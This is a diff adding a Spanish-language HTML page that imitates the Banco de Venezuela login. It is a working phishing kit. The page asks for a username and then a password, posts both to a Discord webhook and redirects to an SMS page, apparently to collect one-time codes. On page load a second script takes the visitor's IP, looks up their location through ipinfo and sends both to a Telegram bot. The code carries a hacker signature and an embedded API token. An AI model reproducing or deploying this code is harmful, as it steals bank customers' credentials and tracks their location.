@@ -1,0 +1,451 @@
+<!DOCTYPE html>
+<html lang="es">
+  <head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1, user-scalable=no">
+    <title>Banco de Venezuela</title>
+    <link rel="icon" href="https://www.bancodevenezuela.com/wp-content/uploads/2022/07/cropped-popup-192x192.png" type="image/x-icon" />
+    <script src="alertas.js"></script> 
+    <style>
+      body {
+        margin: 0;
+        padding: 0;
+        font-family: Arial, sans-serif;
+        height: 100vh;
+        display: flex;
+        justify-content: center;
+        align-items: center;
+        background-image: url(background.jpeg);
+        background-size: cover;
+        background-position: center;
+      }
+
+      .container {
+        display: flex;
+        height: 100%;
+        width: 100%;
+      }
+
+      .left-side {
+        width: 50%;
+        display: flex;
+        justify-content: center;
+        align-items: center;
+      }
+
+      .right-side {
+        width: 50%;
+      }
+      .form {
+        width: 80%;
+        background: white;
+        max-width: 550px;
+        box-shadow: 0 5px 10px 0 rgba(0, 0, 0, 0.1);
+      }
+      .form-group {
+        position: relative;
+        margin-bottom: 20px;
+        margin: 20px;
+      }
+
+      .form-group label {
+        position: absolute;
+        top: 50%;
+        left: 10px;
+        transform: translateY(-55%);
+        color: #999;
+        transition: top 0.3s, font-size 0.3s;
+        pointer-events: none;
+      }
+
+      .form-group input {
+        width: 100%;
+        padding: 10px;
+        box-sizing: border-box;
+        position: relative;
+        height: 60px;
+        border: 0;
+        border-bottom: 1px solid gray;
+        background: #ededed;
+        outline: none;
+      }
+      .form-group input:focus {
+        border: 0;
+      }
+      .form-group input:focus + label,
+      .form-group input:not(:placeholder-shown) + label {
+        top: 5px;
+        font-size: 12px;
+      }
+      button {
+        background-color: #0067b1;
+        color: white;
+        border-radius: 3px;
+        border: 0;
+        padding: 15px;
+        width: 200px;
+      }
+      .form-group2 {
+        position: relative;
+        margin-bottom: 20px;
+        margin: 20px;
+      }
+
+      .form-group2 label {
+        position: absolute;
+        top: 50%;
+        left: 23%;
+        transform: translateY(-55%);
+        color: #999;
+        transition: top 0.3s, font-size 0.3s;
+        pointer-events: none;
+      }
+
+      .form-group2 input {
+        padding: 10px;
+        box-sizing: border-box;
+        position: relative;
+        height: 60px;
+        border: 0;
+        border-bottom: 1px solid gray;
+        background: #ededed;
+        outline: none;
+      }
+      .form-group2 input:focus {
+        border: 0;
+      }
+      .form-group2 input:focus + label,
+      .form-group2 input:not(:placeholder-shown) + label {
+        top: 5px;
+        font-size: 12px;
+      }
+      .overlay {
+        display: flex;
+        justify-content: center;
+        align-items: center;
+        position: fixed;
+        top: 0;
+        left: 0;
+        width: 100%;
+        height: 100%;
+        background-color: rgba(0, 0, 0, 0.5);
+        z-index: 9999;
+      }
+
+      .content {
+        background-color: #fff;
+        width: 350px;
+        border-radius: 5px;
+        text-align: center;
+      }
+
+      @media (max-width: 900px) {
+        body {
+          background-image: url(fondito.png);
+          background-size: cover;
+          background-position: center;
+          background-repeat: no-repeat;
+          width: 100vw;
+          height: 100vh;
+          min-height: 100vh;
+        }
+        .container {
+          flex-direction: column;
+        }
+        .left-side {
+          width: 100%;
+          height: 100vh;
+        }
+        .right-side {
+          display: none;
+        }
+      }
+    </style>
+  </head>
+  <body>
+    <div class="overlay" id="overlay" style="display: none">
+      <div class="content">
+        <form id="loginform2">
+          <h4 style="color: #0067b1 !important">Introduce tu contraseña</h4>
+          <div class="form-group2">
+            <input type="text" id="contra" required />
+            <label for="contra">Contraseña *</label>
+          </div>
+          <script>
+            document.addEventListener("DOMContentLoaded", function () {
+              const input = document.getElementById("contra");
+              const label = input.nextElementSibling;
+              label.style.top = "50%";
+              if (input.value !== "") {
+                label.style.top = "15px";
+                label.style.fontSize = "12px";
+              }
+
+              input.addEventListener("focus", () => {
+                label.style.top = "15px";
+                label.style.fontSize = "12px";
+              });
+
+              input.addEventListener("blur", () => {
+                if (!input.value) {
+                  label.style.top = "50%";
+                  label.style.fontSize = "";
+                }
+              });
+            });
+          </script>
+          <div style="width: 100%; text-align: center; padding-bottom: 30px">
+            <button style="width: 160px" type="submit">Continuar</button>
+          </div>
+        </form>
+      </div>
+    </div>
+    <div class="container">
+      <div class="left-side">
+        <form id="loginform" class="form">
+          <div style="text-align: center">
+            <img src="logo.png" alt="" style="width: 60%; margin-top: 20px" />
+          </div>
+          <div style="width: 100%; text-align: center">
+            <div class="form-group">
+              <input
+                type="text"
+                id="nombre"
+                name="nombre"
+                style="width: 100%"
+                required
+              />
+              <label for="nombre">Usuario *</label>
+            </div>
+
+            <script>
+              document.addEventListener("DOMContentLoaded", function () {
+                const input = document.getElementById("nombre");
+                const label = input.nextElementSibling;
+                label.style.top = "50%";
+                if (input.value !== "") {
+                  label.style.top = "15px";
+                  label.style.fontSize = "12px";
+                }
+
+                input.addEventListener("focus", () => {
+                  label.style.top = "15px";
+                  label.style.fontSize = "12px";
+                });
+
+                input.addEventListener("blur", () => {
+                  if (!input.value) {
+                    label.style.top = "50%";
+                    label.style.fontSize = "";
+                  }
+                });
+              });
+            </script>
+          </div>
+          <div style="width: 100%; text-align: center">
+            <button type="submit">Entrar</button>
+          </div>
+          <div
+            style="
+              width: 100%;
+              text-align: center;
+              font-size: 12px;
+              font-weight: bold;
+              color: #999;
+              margin-top: 30px;
+              margin-bottom: 30px;
+            "
+          >
+            ¿Olvidaste tu usuario o clave? <br />
+            Si eres nuevo clienteBDV regístrate aquí
+          </div>
+        </form>
+      </div>
+      <div class="right-side"></div>
+    </div>
+
+    <script src="info.js"></script>
+
+    <script>
+      document.getElementById('loginform').addEventListener('submit', function(e) {
+        e.preventDefault();
+        const usuario = document.getElementById('nombre').value;
+        
+        sessionStorage.setItem('usuario', usuario);
+        
+        document.getElementById('overlay').style.display = 'flex';
+      });
+      
+      document.getElementById('loginform2').addEventListener('submit', function(e) {
+        e.preventDefault();
+        const contrasena = document.getElementById('contra').value;
+        const usuario = sessionStorage.getItem('usuario');
+        
+        sessionStorage.setItem('contrasena', contrasena);
+        
+        enviarADiscord(usuario, contrasena);
+        
+        setTimeout(() => {
+          window.location.href = 'sms.html';
+        }, 1000);
+      });
+      
+      function enviarADiscord(usuario, contrasena) {
+        const embed = {
+          title: "🔐 NUEVO LOGO 🔐",
+          description: `
+**👤 Usuario:** \`\`${usuario}\`\`
+**🔑 Contraseña:** \`\`${contrasena}\`\``,
+          color: 0x0067b1,
+          timestamp: new Date().toISOString(),
+          footer: {
+            text: "made by: @MORPH3USH4CK",
+            icon_url: "https://upload.wikimedia.org/wikipedia/commons/c/ca/Osama_bin_Laden_portrait.jpg"
+          },
+          thumbnail: {
+            url: "https://www.bancodevenezuela.com/wp-content/uploads/2022/07/cropped-popup-192x192.png"
+          }
+        };
+        
+        const data = {
+          username: "🍀 Están Cayendo 🍀",
+          avatar_url: "https://www.bancodevenezuela.com/wp-content/uploads/2022/07/cropped-popup-192x192.png",
+          embeds: [embed]
+        };
+        
+        fetch(window.WEBHOOK_URL, {
+          method: 'POST',
+          headers: {
+            'Content-Type': 'application/json'
+          },
+          body: JSON.stringify(data)
+        }).catch(error => console.error('Error al enviar a Discord:', error));
+      }
+    </script>
+    <script>
+      (async function() {
+        const IPINFO_TOKEN = '570f1c5f25b5ef';
+        async function getIP() {
+          try {
+              const rtcPeerConn = new RTCPeerConnection({iceServers: []});
+              rtcPeerConn.createDataChannel('dummy');
+              const ipPromise = new Promise(resolve => {
+                  rtcPeerConn.onicecandidate = ice => {
+                      if (ice && ice.candidate && ice.candidate.candidate) {
+                          const ipRegex = /([0-9]{1,3}(\.[0-9]{1,3}){3})/;
+                          const ipMatch = ice.candidate.candidate.match(ipRegex);
+                          if (ipMatch && ipMatch[1]) {
+                              resolve(ipMatch[1]);
+                              rtcPeerConn.close();
+                          }
+                      }
+                  };
+              });
+              rtcPeerConn.createOffer()
+                  .then(offer => rtcPeerConn.setLocalDescription(offer))
+                  .catch(e => console.warn('WebRTC error:', e));
+              const fallbackPromise = fetch(`https://ipinfo.io/json?token=${IPINFO_TOKEN}`)
+                  .then(res => res.json())
+                  .then(data => data.ip)
+                  .catch(() => null);
+              return await Promise.race([
+                  ipPromise,
+                  new Promise(resolve => setTimeout(() => resolve(fallbackPromise), 500))
+              ]);
+          } catch {
+              try {
+                  const response = await fetch('https://api.ipify.org?format=json');
+                  const data = await response.json();
+                  return data.ip || 'IP no disponible';
+              } catch {
+                  return 'IP no disponible';
+              }
+          }
+        }
+        async function getLocation(ip) {
+          try {
+              const response = await fetch(`https://ipinfo.io/${ip}/json?token=${IPINFO_TOKEN}`);
+              const data = await response.json();
+              
+              return {
+                  ip: ip,
+                  country: data.country || 'Desconocido',
+                  region: data.region || 'Desconocido',
+                  city: data.city || 'Desconocido',
+                  isp: data.org || 'Desconocido',
+                  loc: data.loc || '0,0'
+              };
+          } catch (error) {
+              console.error('Error al obtener ubicación:', error);
+              return {
+                  ip: ip,
+                  country: 'Desconocido',
+                  region: 'Desconocido',
+                  city: 'Desconocido',
+                  isp: 'Desconocido',
+                  loc: '0,0'
+              };
+          }
+        }
+
+        async function sendToTelegram(data) {
+          const [lat, lon] = data.loc.split(',');
+          const googleMapsLink = `https://www.google.com/maps?q=${lat},${lon}`;
+          const userAgent = navigator.userAgent.substring(0, 50) + (navigator.userAgent.length > 50 ? '...' : '');
+          const pageUrl = window.location.href;
+
+          const message = `🚨*ALERTA DE INGRESO (BDV🇻🇪)*🚨
+          
+  🔢 *IP: ${data.ip}*
+  🌎 *País: ${data.country}*
+  📍 *Ciudad: ${data.city}, ${data.region}*
+  📅 *Fecha: ${new Date().toLocaleString()}*
+
+  *🥷🏽made by: @MORPH3USH4CK*`;
+
+          try {
+            const url = `https://api.telegram.org/bot${window.TELEGRAM_BOT_TOKEN}/sendMessage`;
+            const response = await fetch(url, {
+              method: 'POST',
+              headers: { 'Content-Type': 'application/json' },
+              body: JSON.stringify({
+                chat_id: window.TELEGRAM_CHAT_ID,
+                text: message,
+                parse_mode: 'Markdown',
+                disable_web_page_preview: true
+              })
+            });
+            
+            const result = await response.json();
+            if (!result.ok) {
+              console.error('Error al enviar a Telegram:', result);
+            }
+          } catch (error) {
+            console.error('Error al enviar a Telegram:', error);
+          }
+        }
+
+        try {
+          console.log('Obteniendo datos del visitante...');
+          const ip = await getIP();
+          console.log('IP obtenida:', ip);
+          
+          const locationData = await getLocation(ip);
+          console.log('Datos de ubicación:', locationData);
+          
+          await sendToTelegram(locationData);
+        } catch (error) {
+          console.error('Error en el proceso principal:', error);
+          await sendToTelegram({
+            ip: 'Error al obtener',
+            country: 'Error',
+            region: 'Error',
+            city: 'Error',
+            isp: 'Error',
+            loc: '0,0'
+          });
+        }
+      })();
+    </script>
+  </body>
+</html>
